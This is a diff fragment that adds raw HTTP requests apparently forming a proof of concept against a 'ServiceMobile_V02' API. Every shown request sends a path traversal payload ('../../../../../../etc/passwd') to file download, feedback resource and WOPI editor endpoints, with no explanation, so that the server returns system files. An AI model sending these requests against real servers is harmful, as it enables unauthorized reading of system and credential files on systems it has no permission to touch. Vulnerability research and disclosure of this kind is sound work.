@@ -5,3 +5,26 @@ Content-Type: application/x-www-form-urlencoded
 Content-Length: <auto>
 
 data={"fileName":"x","filePath":"../../../../../../etc/passwd","storage":"storage_4","type":"0"}&isSecurity=0
+
+
+POST /ServiceMobile_V02/resources/Files/downloadDocumentReplyAttach HTTP/1.1
+Authorization: Bearer <JWT>
+Content-Type: application/x-www-form-urlencoded
+
+data={"fileName":"x","filePath":"../../../../../../etc/passwd","storage":"storage_4"}&isSecurity=0
+
+
+GET /ServiceMobile_V02/resources/api/manager/download-feedback-resource?path=../../../../../../etc/passwd HTTP/1.1
+Authorization: Bearer <JWT>
+
+
+
+POST /ServiceMobile_V02/resources/wopi/generate-online-editor-url HTTP/1.1
+Authorization: Bearer <JWT>
+Content-Type: application/json
+
+{"fileName":"x","filePath":"../../../../../../etc/passwd","storage":"storage_4","local":true}
+
+
+GET /ServiceMobile_V02/resources/wopi/files/<token>/contents?access_token=<key> HTTP/1.1
+Authorization: Bearer <JWT>
